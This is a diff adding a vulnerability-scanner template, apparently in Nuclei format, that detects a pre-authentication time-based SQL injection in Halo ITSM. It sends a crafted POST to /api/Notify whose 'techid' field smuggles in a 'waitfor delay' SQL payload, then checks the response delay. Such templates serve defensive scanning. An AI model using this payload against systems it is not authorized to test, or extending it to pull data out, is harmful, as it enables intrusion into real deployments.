@@ -1,0 +1,33 @@
+id: halo-tism-sqli
+name: Halo ITSM - Pre-Authentication SQL Injection
+author: rootxharsh,iamnoooob,pdresearch
+severity: critical
+description: A Time-Based SQL Injection vulnerability in Halo ITSM allows unauthenticated attackers to execute malicious SQL queries by leveraging time delays, potentially leading to data exfiltration, privilege escalation, or full system compromise.
+tags:
+- halo
+- itsm
+- sqli
+- time-based-sqli
+- vuln
+- nuclei
+references:
+- https://slcyber.io/assetnote-security-research-center/loose-types-sink-ships-pre-authentication-sql-injection-in-halo-itsm/
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+variables:
+  string: '6057459994'
+  randstr: VMRGs4x5wbL4ZoEZ
+requests:
+- raw:
+  - "POST /api/Notify HTTP/1.1\nHost: {{Host}}\nContent-Type: application/json\n\n{\n  \"sessionid\": \"VMRGs4x5wbL4ZoEZ\",\n  \"tracking0\": \"6057459994\",\n  \"techid\": \"1;waitfor delay '0:0:6'--\",\n  \"pickuptime\": \"2025-03-03T10:00:00\",\n  \"lastactiontime\": \"2025-03-03T10:00:00\",\n  \"chatlog\": \"VMRGs4x5wbL4ZoEZ\"\n}"
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration>=6
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - contains(body, "ok")
